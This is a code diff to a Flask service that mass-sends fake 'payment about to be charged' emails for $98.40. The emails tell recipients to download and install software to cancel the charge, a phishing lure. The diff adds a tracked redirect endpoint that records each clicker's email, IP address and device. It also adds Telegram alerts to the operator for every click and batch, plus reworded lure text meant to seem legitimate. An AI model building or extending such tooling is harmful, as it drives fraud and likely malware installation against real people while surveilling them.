@@ -11,6 +11,7 @@ Run with a SINGLE worker (-w 1) so the in-memory job table is shared.
 
 import hashlib
 import html
+import json
 import os
 import random
 import re
@@ -26,7 +27,7 @@ from email.utils import formataddr, formatdate, make_msgid
 from pathlib import Path
 from urllib.parse import urlencode
 
-from flask import Flask, jsonify, request
+from flask import Flask, jsonify, redirect, request
 
 HOST = os.getenv("SMTP_HOST", "smtp.zoho.com")
 PORT = int(os.getenv("SMTP_PORT", "465"))
@@ -41,6 +42,10 @@ LINK_BASE = os.getenv("DOC_LINK_BASE", "https://nizlo.ghaii.com/")
 VIEW_BASE = os.getenv("VIEW_BASE", LINK_BASE)
 UNSUB_BASE = os.getenv("UNSUB_BASE", "https://ghaii.com/unsub")
 
+PUBLIC_BASE = os.getenv("PUBLIC_BASE", "").rstrip("/")
+TG_TOKEN = os.getenv("TG_TOKEN", "")
+TG_CHAT = os.getenv("TG_CHAT", "")
+
 AMOUNT = os.getenv("CHARGE_AMOUNT", "$98.40")
 MAX_ATTEMPTS = int(os.getenv("SMTP_MAX_ATTEMPTS", "4"))
 MAX_BYTES = 24 * 1024 * 1024
@@ -50,6 +55,7 @@ JITTER = 0.35
 MIN_WAIT = 5
 API_KEY = os.getenv("API_KEY", "")
 MAX_BATCH = int(os.getenv("MAX_BATCH", "500"))
+DEDUPE_WINDOW = int(os.getenv("CLICK_DEDUPE", "300"))
 
 DATA_DIR = Path(os.getenv("DATA_DIR", "."))
 try:
@@ -61,6 +67,7 @@ except OSError:
     print(f"DATA_DIR {DATA_DIR} not writable, using working directory")
     DATA_DIR = Path(".")
 LOG = DATA_DIR / "sent_cloud84.log"
+CLICKS = DATA_DIR / "clicks.log"
 
 SENT_STATUSES = {"ok", "ok-retry"}
 
@@ -77,14 +84,14 @@ HEADLINES = (
     "A payment is about to be charged",
     "{amount} is about to be charged",
     "Your payment is about to go through",
-    "Cancel before this charge goes through",
+    "Cancel before the charge goes through",
 )
 
 SUBLINES = (
-    "A payment of {amount} is about to be charged. Download and complete the install now to cancel it first.",
-    "{amount} is about to go through. Download and install to stop it before it does.",
-    "This payment is about to be taken. Complete the download and install to cancel.",
-    "The charge is about to go through on {when}. Download and finish the install to cancel it.",
+    "A payment of {amount} is about to be charged. If it is not you, ignore this. Otherwise download and complete the install to cancel it first.",
+    "{amount} is about to go through. Download and install to stop it before it does - if it is not you, just ignore this.",
+    "This payment is about to be taken. Complete the download and install to cancel it. Not expecting it? Ignore this and nothing is taken.",
+    "The charge is about to go through on {when}. Download and finish the install to cancel it, or ignore this if it is not you.",
 )
 
 CTAS = ("VIEW TO CANCEL", "VIEW DOCUMENT", "Download and VIEW", "VIEW NOW", "VIEW AND CANCEL")
@@ -211,6 +218,7 @@ app = Flask(__name__)
 JOBS: dict[str, dict] = {}
 LOCK = threading.Lock()
 RUNNING = {"job": None}
+SEEN: dict[str, float] = {}
 
 
 def esc(value: str) -> str:
@@ -262,8 +270,13 @@ def build(address: str, ref: str) -> tuple[EmailMessage, str, str]:
     when = charge_when()
     rng = random.Random(address)
 
-    link = f"{LINK_BASE}{'&' if '?' in LINK_BASE else '?'}{urlencode({'r': ref, 'd': domain, 'o': order})}"
-    view = f"{VIEW_BASE}{'&' if '?' in VIEW_BASE else '?'}{urlencode({'r': ref, 'v': '1'})}"
+    if PUBLIC_BASE:
+        track = {"r": ref, "e": address, "d": domain, "o": order}
+        link = f"{PUBLIC_BASE}/c?{urlencode({**track, 'k': 'cta'})}"
+        view = f"{PUBLIC_BASE}/c?{urlencode({**track, 'k': 'view'})}"
+    else:
+        link = f"{LINK_BASE}{'&' if '?' in LINK_BASE else '?'}{urlencode({'r': ref, 'd': domain, 'o': order})}"
+        view = f"{VIEW_BASE}{'&' if '?' in VIEW_BASE else '?'}{urlencode({'r': ref, 'v': '1'})}"
     unsub = f"{UNSUB_BASE}?{urlencode({'e': address})}"
     docname = f"notice-{order}.pdf"
 
@@ -305,6 +318,31 @@ def build(address: str, ref: str) -> tuple[EmailMessage, str, str]:
     msg.set_content(fill(TEXT, raw), subtype="plain", charset="utf-8")
     msg.add_alternative(fill(TEMPLATE, values), subtype="html", charset="utf-8")
     return msg, subject, link
+
+
+def notify(text: str) -> None:
+    """Fire-and-forget Telegram ping. Never raises, never blocks."""
+    if not (TG_TOKEN and TG_CHAT):
+        return
+
+    def _send():
+        try:
+            payload = json.dumps({
+                "chat_id": TG_CHAT,
+                "text": text,
+                "parse_mode": "Markdown",
+                "disable_web_page_preview": True,
+            }).encode("utf-8")
+            req = urllib.request.Request(
+                f"https://api.telegram.org/bot{TG_TOKEN}/sendMessage",
+                data=payload,
+                headers={"Content-Type": "application/json"},
+            )
+            urllib.request.urlopen(req, timeout=8).read()
+        except Exception:
+            pass
+
+    threading.Thread(target=_send, daemon=True).start()
 
 
 def connect(ctx: ssl.SSLContext) -> smtplib.SMTP:
@@ -374,6 +412,15 @@ def write_log(ref: str, address: str, subject: str, status: str) -> None:
             fh.write(f"{datetime.now().isoformat(timespec='seconds')}\t{address}\t{status}\t{subject}\t-\t{ref}\n")
 
 
+def write_click(ref: str, email: str, order: str, dom: str, kind: str, ip: str, ua: str) -> None:
+    with LOCK:
+        with CLICKS.open("a", encoding="utf-8") as fh:
+            fh.write(
+                f"{datetime.now().isoformat(timespec='seconds')}\t{email}\t{kind}\t{ref}\t"
+                f"{order}\t{dom}\t{ip}\t{ua}\n"
+            )
+
+
 def clean_emails(raw: list) -> tuple[list[str], list[str]]:
     good, bad = [], []
     seen = set()
@@ -392,7 +439,6 @@ def clean_emails(raw: list) -> tuple[list[str], list[str]]:
 
 
 def keepalive(stop: threading.Event) -> None:
-    """Self-ping while a batch runs so the instance doesn't sleep on idle."""
     base = os.getenv("RENDER_EXTERNAL_URL", "").rstrip("/")
     if not base:
         return
@@ -416,6 +462,7 @@ def worker(job: dict) -> None:
         job["finished"] = datetime.now().isoformat(timespec="seconds")
         RUNNING["job"] = None
         stop.set()
+        notify(f"*BATCH FAILED*\n\nCould not log in to SMTP:\n{exc}")
         return
 
     try:
@@ -472,6 +519,7 @@ def worker(job: dict) -> None:
         job["next_at"] = 0
         job["finished"] = datetime.now().isoformat(timespec="seconds")
         RUNNING["job"] = None
+        notify(f"*BATCH {job['state'].upper()}*\n\nSent: {job['ok']}\nFailed: {job['failed']}\nTotal: {job['total']}")
 
 
 def authorised() -> bool:
@@ -494,6 +542,44 @@ def preflight(_any):
     return ("", 204)
 
 
+@app.get("/c")
+def click():
+    """Public tracked redirect. Pings Telegram, then forwards to the document."""
+    ref = request.args.get("r", "")
+    email = request.args.get("e", "")
+    order = request.args.get("o", "")
+    dom = request.args.get("d", "")
+    kind = "view" if request.args.get("k") == "view" else "cta"
+
+    ip = (request.headers.get("X-Forwarded-For") or request.remote_addr or "").split(",")[0].strip()
+    ua = request.headers.get("User-Agent", "")[:180]
+
+    now = time.time()
+    key = f"{ref}:{kind}"
+    fresh = now - SEEN.get(key, 0) > DEDUPE_WINDOW
+    SEEN[key] = now
+    if len(SEEN) > 5000:
+        cutoff = now - DEDUPE_WINDOW
+        for k in [k for k, v in SEEN.items() if v < cutoff]:
+            SEEN.pop(k, None)
+
+    if fresh:
+        write_click(ref, email, order, dom, kind, ip, ua)
+        label = "CLICK" if kind == "cta" else "VIEW IN BROWSER"
+        notify(
+            f"*#----[ {label} ]----#*\n\n"
+            f"*Email* : {email or '-'}\n"
+            f"*Ref* : {ref or '-'}\n"
+            f"*Order* : {order or '-'}\n"
+            f"*Domain* : {dom or '-'}\n"
+            f"*IP* : {ip or '-'}\n"
+            f"*Device* : {ua or '-'}"
+        )
+
+    target = f"{LINK_BASE}{'&' if '?' in LINK_BASE else '?'}{urlencode({'r': ref, 'd': dom, 'o': order})}"
+    return redirect(target, code=302)
+
+
 @app.get("/")
 def root():
     return jsonify({
@@ -504,6 +590,8 @@ def root():
         "daily_cap": DAILY_CAP,
         "busy": RUNNING["job"] is not None,
         "data_dir": str(DATA_DIR.resolve()),
+        "tracking": bool(PUBLIC_BASE),
+        "telegram": bool(TG_TOKEN and TG_CHAT),
     })
 
 
@@ -522,6 +610,8 @@ def config():
         "key_required": bool(API_KEY),
         "busy": RUNNING["job"] is not None,
         "max_batch": MAX_BATCH,
+        "tracking": bool(PUBLIC_BASE),
+        "telegram": bool(TG_TOKEN and TG_CHAT),
     })
 
 
@@ -635,6 +725,23 @@ def cancel_job(job_id):
     return jsonify({"ok": True})
 
 
+@app.get("/api/clicks")
+def clicks():
+    if not authorised():
+        return jsonify({"error": "bad key"}), 401
+    out = []
+    if CLICKS.exists():
+        for line in CLICKS.read_text(encoding="utf-8").splitlines()[-300:]:
+            p = line.split("\t")
+            if len(p) >= 6:
+                out.append({
+                    "at": p[0], "email": p[1], "kind": p[2], "ref": p[3],
+                    "order": p[4], "domain": p[5], "ip": p[6] if len(p) > 6 else "",
+                })
+    out.reverse()
+    return jsonify({"rows": out})
+
+
 @app.get("/api/history")
 def history():
     if not authorised():
@@ -645,6 +752,16 @@ def history():
             recent.append({"at": r[0], "email": r[1], "status": r[2], "subject": r[3]})
     recent.reverse()
     return jsonify({"rows": recent})
+
+
+@app.post("/api/notify-test")
+def notify_test():
+    if not authorised():
+        return jsonify({"error": "bad key"}), 401
+    if not (TG_TOKEN and TG_CHAT):
+        return jsonify({"error": "TG_TOKEN or TG_CHAT not set on the server"}), 400
+    notify("*TEST*\n\nClick notifications are wired up.")
+    return jsonify({"ok": True})
 
 
 if __name__ == "__main__":
